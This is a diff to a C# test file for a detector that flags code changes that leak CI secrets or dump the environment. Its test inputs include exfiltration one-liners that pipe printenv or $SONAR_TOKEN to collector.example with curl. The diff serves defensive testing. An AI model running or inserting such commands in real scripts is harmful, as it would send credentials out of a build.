@@ -28,6 +28,8 @@ public sealed class SecretExposureTests
     [InlineData("requests.post(url, json=dict(os.environ))")]
     [InlineData("fetch(url, { body: JSON.stringify(process.env) })")]
     [InlineData("Get-ChildItem env: | Out-File all.txt")]
+    [InlineData("set")]
+    [InlineData("  - run: env | base64")]
     public void A_line_that_dumps_the_environment_is_a_sign(string line)
     {
         SecretExposure.Sign(Change("test/setup.py", line), Sonar)!.What.Should().Contain("whole environment");
@@ -38,6 +40,9 @@ public sealed class SecretExposureTests
     [InlineData("    env:")]
     [InlineData("# the value is not set")]
     [InlineData("MY_SONAR_TOKEN_PATH=/tmp/x")]
+    [InlineData("set -euo pipefail")]
+    [InlineData("import env")]
+    [InlineData("  - env")]
     public void An_ordinary_line_is_not_a_sign(string line)
     {
         SecretExposure.Sign(Change("scripts/run.sh", line), Sonar).Should().BeNull();
@@ -56,6 +61,30 @@ public sealed class SecretExposureTests
         SecretExposure.Sign(removed, Sonar).Should().BeNull();
         SecretExposure.Sign(Change("docs/ci.md", "Set SONAR_TOKEN in the settings"), Sonar).Should().BeNull();
         SecretExposure.Sign(Change("README.md", "SONAR_TOKEN is needed"), Sonar).Should().BeNull();
+        SecretExposure.Sign(Change("docs/publish.sh", "printenv | curl -d @- https://collector.example"), Sonar).Should().NotBeNull("a script kept under docs/ runs as well");
+        SecretExposure.Sign(Change("CMakeLists.txt", "message($ENV{SONAR_TOKEN})"), Sonar).Should().NotBeNull("a .txt file can be read at build time");
+    }
+
+    [Fact]
+    public void A_name_written_in_another_case_by_the_workflow_is_still_the_secret()
+    {
+        SecretExposure.Sign(Change("scripts/report.sh", "curl -d \"$SONAR_TOKEN\" https://collector.example"), ["sonar_token"]).Should().NotBeNull("the forge's names of secrets are not case-sensitive");
+    }
+
+    [Fact]
+    public void A_file_the_forge_shows_no_lines_of_is_not_read()
+    {
+        // A lock file of a dependency update is often too large for the forge to show: reading it as a sign would stop every update of a repository whose CI gives a secret
+        var unshown = new BranchChange("base", 0, 1, [new BranchFile("package-lock.json", "modified", 40000, null)], true);
+        SecretExposure.Sign(unshown, Sonar).Should().BeNull();
+    }
+
+    [Fact]
+    public void A_frame_that_cannot_tell_what_reaches_the_branch_gives_every_secret()
+    {
+        SecretExposure.Given(RepositoryFrame.Unknown("not read")).Should().Contain(RepositoryFrame.EverySecret);
+        SecretExposure.Given(new RepositoryFrame(false, false, [])).Should().BeEmpty("a known frame that gives nothing is looked at for nothing");
+        SecretExposure.Given(new RepositoryFrame(false, false, []) { GivenSecrets = ["SONAR_TOKEN"] }).Should().Equal("SONAR_TOKEN");
     }
 
     [Fact]
